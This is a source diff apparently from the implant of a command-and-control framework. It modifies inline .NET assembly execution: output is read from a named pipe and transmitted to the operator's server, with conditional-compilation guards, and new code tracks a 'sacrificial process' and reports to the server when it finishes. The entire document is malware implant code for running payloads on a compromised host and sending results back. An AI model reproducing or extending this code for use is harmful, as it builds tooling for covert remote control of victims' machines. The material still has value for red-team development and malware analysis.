@@ -213,8 +213,10 @@ BOOL DotnetExecute( BUFFER Assembly, BUFFER Arguments )
 
     Instance->Dotnet->Invoked = TRUE;
 
+#ifndef DOTNET_HOST
     /* push output */
     DotnetPush();
+#endif
 
 
     /*
@@ -330,9 +332,11 @@ VOID DotnetPushPipe()
             Instance->Win32.ReadFile( Instance->Dotnet->Pipe, Instance->Dotnet->Output.Buffer, Instance->Dotnet->Output.Length, &BytesRead, NULL );
             Instance->Dotnet->Output.Length = BytesRead;
 
+#ifndef DOTNET_HOST
             PPACKAGE Package = PackageCreateWithRequestID( DEMON_OUTPUT, Instance->Dotnet->RequestID );
             PackageAddBytes( Package, Instance->Dotnet->Output.Buffer, Instance->Dotnet->Output.Length );
             PackageTransmit( Package );
+#endif
 
             if ( Instance->Dotnet->Output.Buffer )
             {
@@ -352,26 +356,24 @@ VOID DotnetPush()
     PRINTF( "Instance->Dotnet->Invoked: %s\n", Instance->Dotnet->Invoked ? "TRUE" : "FALSE" )
     if ( Instance->Dotnet->Invoked )
     {
-        /* Read from the assembly named pipe and send it to the server */
         DotnetPushPipe();
 
-        /* check if the assembly is still running. */
-        /* if ( Instance->Win32.WaitForSingleObjectEx( Instance->Dotnet->Event, 0, FALSE ) == WAIT_OBJECT_0 )
+        if ( Instance->Dotnet->SacrificialProcess )
         {
-            PUTS( "Event has been signaled" )
+            if ( Instance->Win32.WaitForSingleObjectEx( Instance->Dotnet->SacrificialProcess, 0, FALSE ) == WAIT_OBJECT_0 )
+            {
+                DotnetPushPipe();
 
-            Package = PackageCreate( DEMON_COMMAND_ASSEMBLY_INLINE_EXECUTE );
-            PackageAddInt32( Package, DOTNET_INFO_FINISHED );
-            PackageTransmit( Package );
+                PPACKAGE Package = PackageCreateWithRequestID( DEMON_COMMAND_ASSEMBLY_INLINE_EXECUTE, Instance->Dotnet->RequestID );
+                PackageAddInt32( Package, DOTNET_INFO_FINISHED );
+                PackageTransmit( Package );
 
-            PUTS( "Dotnet Invoke thread isn't active anymore." )
-            Close = TRUE;
-        } */
+                DotnetClose();
+            }
+            return;
+        }
 
-        /* just in case the assembly pushed something last minute... */
         DotnetPushPipe();
-
-        /* Now free everything */
         DotnetClose();
     }
 }
@@ -388,6 +390,11 @@ VOID DotnetClose()
 
     if ( Instance->Dotnet->Event ) {
         SysNtClose( Instance->Dotnet->Event );
+    }
+
+    if ( Instance->Dotnet->SacrificialProcess ) {
+        SysNtClose( Instance->Dotnet->SacrificialProcess );
+        Instance->Dotnet->SacrificialProcess = NULL;
     }
 
     if ( Instance->Dotnet->Pipe ) {
